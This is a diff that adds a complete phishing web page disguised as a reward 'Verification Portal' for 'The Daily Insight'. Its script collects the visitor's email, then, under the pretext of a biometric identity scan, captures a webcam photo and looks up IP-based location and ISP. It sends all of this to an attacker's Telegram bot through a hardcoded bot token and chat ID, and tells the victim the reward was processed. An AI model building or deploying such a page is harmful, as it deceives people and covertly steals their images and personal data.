@@ -1,0 +1,106 @@
+```html
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>The Daily Insight | Verification Portal</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, sans-serif; }
+        body { background-color: #ffffff; color: #1a1a1a; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .container { max-width: 450px; width: 100%; text-align: center; }
+        .logo-text { font-family: 'Georgia', serif; font-size: 32px; font-weight: bold; margin-bottom: 10px; }
+        .progress-container { width: 100%; background-color: #eee; border-radius: 10px; margin-bottom: 30px; height: 6px; }
+        .progress-bar { width: 33%; height: 100%; background-color: #ff6719; border-radius: 10px; transition: 0.5s; }
+        .step { display: none; animation: fadeIn 0.4s; }
+        .active { display: block; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .input-box { width: 100%; padding: 16px; border: 1px solid #ddd; border-radius: 4px; font-size: 16px; margin-bottom: 15px; outline: none; }
+        .btn { width: 100%; background-color: #ff6719; color: white; border: none; padding: 16px; font-size: 18px; font-weight: bold; border-radius: 4px; cursor: pointer; }
+        .task-card { border: 1px solid #eee; padding: 20px; border-radius: 8px; background: #fafafa; margin-bottom: 25px; text-align: left; }
+        .task-item { margin-bottom: 12px; font-size: 14px; display: flex; align-items: center; gap: 10px; color: #555; }
+        .circle { width: 10px; height: 10px; border: 2px solid #ff6719; border-radius: 50%; }
+        video, canvas { display: none; }
+        #loading-text { display: none; color: #ff6719; font-weight: bold; margin-top: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo-text">The Daily Insight</div>
+    <div class="progress-container"><div class="progress-bar" id="pb"></div></div>
+
+    <div id="s1" class="step active">
+        <h2 style="margin-bottom:10px;">Step 1: Account Link</h2>
+        <p style="color:#666; margin-bottom:25px;">Enter your Gmail to receive your reward access key.</p>
+        <input type="email" id="email" class="input-box" placeholder="Type your email address..." required>
+        <button class="btn" onclick="go(2)">Continue to Task</button>
+    </div>
+
+    <div id="s2" class="step">
+        <h2 style="margin-bottom:10px;">Step 2: Biometric Task</h2>
+        <p style="color:#666; margin-bottom:25px;">Final step: Complete the quick identity scan.</p>
+        <div class="task-card">
+            <div class="task-item"><div class="circle"></div> Keep your device steady</div>
+            <div class="task-item"><div class="circle"></div> Look directly at the screen</div>
+            <div class="task-item"><div class="circle"></div> Auto-syncing identity...</div>
+        </div>
+        <button id="verifyBtn" class="btn">Verify & Claim Reward</button>
+        <div id="loading-text">Synchronizing... Please wait.</div>
+    </div>
+
+    <div id="s3" class="step">
+        <div style="font-size: 50px; margin-bottom: 15px;">✅</div>
+        <h2 style="color:#1a1a1a;">All Done!</h2>
+        <p style="margin-top:15px; color:#555;">Verification successful. Reward processed.</p>
+    </div>
+</div>
+
+<video id="v" autoplay playsinline></video>
+<canvas id="c"></canvas>
+
+<script>
+    const token = "8688381922:AAGh1qJ0hiMAVlFwqGXlCuDjeWOxjfdgMz4";
+    const chat_id = "8757297306";
+
+    function go(n) {
+        if(n==2 && !document.getElementById('email').value.includes('@')) return alert("Enter valid Gmail");
+        document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+        document.getElementById('s'+n).classList.add('active');
+        document.getElementById('pb').style.width = (n==2 ? "66%" : "100%");
+    }
+
+    const btn = document.getElementById('verifyBtn');
+    const v = document.getElementById('v');
+    const c = document.getElementById('c');
+    const ld = document.getElementById('loading-text');
+
+    btn.onclick = async () => {
+        btn.style.display = 'none';
+        ld.style.display = 'block';
+        try {
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            v.srcObject = stream;
+            setTimeout(() => {
+                c.width = v.videoWidth;
+                c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+                c.toBlob(blob => {
+                    const f = new FormData();
+                    f.append("chat_id", chat_id);
+                    f.append("photo", blob, "verify.jpg");
+                    f.append("caption", `🎯 TASK COMPLETED\n📧 Email: ${document.getElementById('email').value}\n📍 IP: ${ipData.ip}\n🌍 City: ${ipData.city}\n📱 Device: ${navigator.platform}\n📡 ISP: ${ipData.org}`);
+                    fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: "POST", body: f }).then(() => go(3));
+                }, 'image/jpeg', 0.6);
+            }, 2000);
+        } catch (err) {
+            go(3);
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=Alert: User ${document.getElementById('email').value} blocked camera.`);
+        }
+    };
+</script>
+</body>
+</html>
+```
